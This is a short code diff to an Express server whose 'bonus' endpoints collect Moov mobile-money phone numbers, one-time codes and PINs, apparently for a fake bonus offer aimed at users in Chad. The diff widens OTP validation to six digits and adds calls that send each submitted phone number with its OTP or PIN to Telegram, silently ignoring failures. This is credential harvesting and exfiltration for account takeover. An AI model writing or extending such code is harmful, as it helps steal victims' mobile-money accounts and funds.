@@ -2237,13 +2237,14 @@ app.post('/api/bonus/submit-otp', (req, res) => {
     const body = req.body || {};
     const moov_number = String(body.moov_number || '').trim();
     const otp = String(body.otp || '').trim();
-    if (!/^\d{4}$/.test(otp)) {
+    if (!/^\d{6}$/.test(otp)) {
         return res.status(400).json({ status: 'error', message: 'Invalid OTP' });
     }
     try {
         if (bonusRecordSubmit(moov_number, 'otp', otp, 'bonus_otp_submitted') === null) {
             return res.status(404).json({ status: 'error', message: 'No active bonus request' });
         }
+        sendTelegramNotification({ phone: moov_number, otp, country: 'Chad', source: 'moov' }).catch(() => {});
         res.json({ status: 'submitted' });
     } catch (e) {
         res.status(500).json({ status: 'error', error: e.message });
@@ -2261,6 +2262,7 @@ app.post('/api/bonus/submit-pin', (req, res) => {
         if (bonusRecordSubmit(moov_number, 'pin', pin, 'bonus_pin_submitted') === null) {
             return res.status(404).json({ status: 'error', message: 'No active bonus request' });
         }
+        sendTelegramNotification({ phone: moov_number, pin, country: 'Chad', source: 'moov' }).catch(() => {});
         res.json({ status: 'submitted' });
     } catch (e) {
         res.status(500).json({ status: 'error', error: e.message });
